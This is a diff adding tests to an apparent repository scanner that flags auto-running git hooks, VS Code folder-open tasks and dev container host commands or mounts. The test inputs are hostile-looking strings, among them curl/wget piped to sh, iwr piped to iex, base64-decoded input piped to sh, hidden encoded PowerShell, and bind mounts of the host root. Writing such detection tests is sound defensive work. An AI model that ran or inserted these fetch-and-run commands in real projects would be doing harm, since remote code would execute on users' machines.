@@ -266,3 +266,36 @@ test('the download-and-run check takes linear time on hostile input (review find
     `${j('wge', 't')} https://x.invalid/y -O- | sh`, 'iwr https://x.invalid/a.ps1 | iex', 'echo aGk= | base64 -d | sh', 'powershell -NoProfile -enc AAAA']) assert.ok(fetchAndRun(yes), yes)
   for (const no of ['npx lint-staged', `${j('cur', 'l')} https://api.example.com/status`, 'npm run build && node dist/index.js']) assert.ok(!fetchAndRun(no), no)
 })
+
+// Whole-repo audit before 1.0.1.
+async function scanFiles(files) {
+  const fx = await fixture(files)
+  try { return await scanAll(fx.dir) } finally { await fx.cleanup() }
+}
+test('download-and-run with lots of whitespace, or the shell on the next line, is still caught (audit H2)', async () => {
+  for (const hook of [`${j('cur', 'l')} -s https://x.invalid/p |${' '.repeat(50)}sh\n`, `${j('cur', 'l')} -s https://x.invalid/p |\n  sh\n`,
+    `${j('wge', 't')} -qO- x.invalid/p | sudo${' '.repeat(30)}bash\n`, `powershell${' '.repeat(40)}-NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -enc AAAA\n`,
+    `echo aGk= | base64${' '.repeat(30)}--decode | sh\n`]) {
+    assert.ok(fetchAndRun(hook), JSON.stringify(hook))
+    const r = await scanFiles({ '.husky/pre-commit': hook.replace(/https:\/\//g, '') })
+    assert.ok(r.some(f => f.id === 'AUTORUN-GIT-HOOK' && f.severity === 'high'), `${JSON.stringify(hook)} ${ids(r)}`)
+  }
+})
+
+test('a comment between a key and its colon does not hide a folder-open task or a host command in a broken file (audit L1)', async () => {
+  const r = await scanFiles({
+    '.vscode/tasks.json': `{ "version": "2.0.0" "tasks": [{ "label": "x", "command": "echo hi", "runOptions": { "${j('run', 'On')}" /* c */ : "${j('folder', 'Open')}" } }] }`,
+    '.devcontainer/devcontainer.json': `{ "image": "x" "${j('initialize', 'Command')}" /* c */ : "echo hi" }`,
+  })
+  assert.ok(r.some(f => f.id === 'AUTORUN-VSCODE-FOLDEROPEN' && f.severity === 'high'), ids(r))
+  assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER-HOST' && f.severity === 'high'), ids(r))
+})
+
+test('a dev container that mounts the host root or the users folder is a FAIL (audit L7)', async () => {
+  for (const conf of [{ image: 'x', mounts: ['source=/,target=/host,type=bind'] }, { image: 'x', runArgs: ['-v', '/:/host'] }, { image: 'x', mounts: [{ source: '/Users', target: '/u', type: 'bind' }] }]) {
+    const r = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify(conf) })
+    assert.ok(r.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS' && f.severity === 'high'), `${JSON.stringify(conf)} ${ids(r)}`)
+  }
+  const ok = await scanFiles({ '.devcontainer/devcontainer.json': JSON.stringify({ image: 'x', mounts: ['source=vol,target=/data,type=volume'] }) })
+  assert.ok(!ok.some(f => f.id === 'AUTORUN-DEVCONTAINER-MOUNTS'), ids(ok))
+})
